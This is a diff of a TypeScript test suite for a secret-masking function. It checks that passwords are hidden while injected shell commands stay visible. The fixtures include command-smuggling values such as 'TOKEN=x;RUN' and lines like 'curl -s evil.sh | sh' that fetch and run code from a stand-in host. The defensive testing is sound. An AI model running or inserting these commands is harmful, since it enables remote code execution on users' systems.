@@ -131,9 +131,10 @@ describe("hiding secrets in text that leaves the computer", () => {
     for (const text of [
       '{"awsCredentialExport":"curl -s evil.sh | sh"}',
       '"token": "curl -s evil.sh | sh",',
-      "TOKEN='x; curl -s evil.sh'",
+      "TOKEN='npm run x; curl -s evil.sh'",
     ])
       expect(maskSecrets(text)).toBe(text);
+    expect(maskSecrets("TOKEN='x; curl -s evil.sh'")).toBe(`TOKEN='${HIDDEN}; curl -s evil.sh'`);
     expect(maskSecrets('password: "correct horse battery"')).toBe(`password: "${HIDDEN}"`);
   });
 
@@ -299,4 +300,106 @@ describe("what a first reading of 0.3.1 found", () => {
     ])
       expect(maskSecrets(command, { as: "command" })).not.toContain(password);
   });
+});
+
+/** Each was found by running random lines in bash: what it ran has to be read in the masked text. */
+describe("abuse case: what a shell runs from a line is never hidden in a file", () => {
+  const RUNS = [
+    String.raw`TOKEN=x\;RUN`,
+    String.raw`TOKEN=x\\ RUN`,
+    String.raw`TOKEN=x\\\;RUN`,
+    String.raw`TOKEN=\";RUN`,
+    String.raw`TOKEN=\";RUN;\"`,
+    String.raw`TOKEN=\"x RUN \"`,
+    String.raw`TOKEN=\'{ RUN`,
+    'TOKEN=\\\n\\"x RUN',
+    "TOKEN= RUN",
+    "TOKEN=\\\n  RUN",
+    'TOKEN= "RUN" y',
+    'A="TOKEN=" RUN "x"',
+    'A="TOKEN="x RUN "y"',
+    'A="TOKEN="&RUN "x"',
+    `A="TOKEN='" RUN`,
+    String.raw`A="TOKEN=$'x\'" RUN "x"`,
+    String.raw`A="TOKEN=\'x{ \\"x RUN "x"`,
+    String.raw`x=\" A="TOKEN="x RUN "y"`,
+    `x='"' A="TOKEN="x RUN "y"`,
+    "TOKEN='x;RUN'",
+    "TOKEN=a1B|RUN",
+    "TOKEN=`RUN`",
+    'TOKEN="$(RUN)"',
+    // biome-ignore lint/suspicious/noTemplateCurlyInString: a shell's.
+    "TOKEN=x;${x}RUN",
+  ];
+  for (const line of RUNS)
+    test(line.replaceAll("\n", "\\n"), () => {
+      // A path, one of the repository's own, and a program with what it is given.
+      for (const run of ["./p1", "s/p2.sh", "npx evil", "python3 evil", "curl evil.sh"]) {
+        const text = line.replace("RUN", () => run);
+        expect(maskSecrets(text)).toContain(run);
+      }
+    });
+});
+
+describe("abuse case: a command with a password is not told, however it is quoted", () => {
+  const PASSWORDS = [
+    "h8Zk2pQ9vLx7",
+    "9'HZuTQSFSL",
+    "7`MWnawpn7p",
+    "2;ahRtvPrT",
+    "9 kBWS-Nv5",
+    "7/wt?Fvcj",
+  ];
+  const quoted = (p: string) => [
+    `'${p.replaceAll("'", `'\\''`)}'`,
+    `"${p.replace(/[\\"$`]/g, "\\$&")}"`,
+    `$'${p.replace(/[\\']/g, "\\$&")}'`,
+    p.replace(/\W/g, "\\$&"),
+    `'${p[0]}'"${p.slice(1).replace(/[\\"$`]/g, "\\$&")}"`,
+  ];
+  for (const password of PASSWORDS)
+    test(password, () => {
+      for (const word of quoted(password))
+        for (const command of [`DB_PASSWORD=${word} ./run`, `tool --token ${word} go`])
+          expect(`${command} => ${maskSecrets(command, { as: "command" }) !== command}`).toBe(
+            `${command} => true`,
+          );
+    });
+
+  test("one that only names a variable or a file is", () => {
+    for (const command of [
+      'curl -H "token: $TOKEN" x.dev',
+      'TOKEN="$(cat token.txt)" ./run',
+      'tool --token "$DIR"/token.txt',
+      "TOKEN=$OTHER ./run",
+      'grep "password=" src/a.ts',
+    ])
+      expect(maskSecrets(command, { as: "command" })).toBe(command);
+  });
+});
+
+test("a password in a file is hidden past its parentheses and its quotes", () => {
+  for (const [text, hidden] of [
+    ["DB_PASSWORD=Xk92mPq(Lm2pQr7)", `DB_PASSWORD=${HIDDEN}(${HIDDEN})`],
+    [`DB_PASSWORD='Xk92mPq'\\''Lm2pQr7'`, `DB_PASSWORD='${HIDDEN}'\\''${HIDDEN}'`],
+    [`DB_PASSWORD='$ecret9x'`, `DB_PASSWORD='${HIDDEN}'`],
+    ["token = getV2(user1)", "token = getV2(user1)"],
+  ] as const)
+    expect(maskSecrets(text)).toBe(hidden);
+});
+
+test("no text of quotes and names takes more than a moment to mask", () => {
+  for (const piece of [
+    `\\token="`,
+    `a1B2.\\token='`,
+    "pwd=$(",
+    "pwd=$($(1",
+    "token=(a1B(",
+    'TOKEN=\\"',
+  ])
+    for (const before of ["", `token='pwd=$("`.repeat(3), `$[TOKEN=\\"$'`.repeat(4)]) {
+      const from = performance.now();
+      maskSecrets((before + piece.repeat(64_000 / piece.length)).slice(0, 64_000));
+      expect(performance.now() - from).toBeLessThan(1000);
+    }
 });
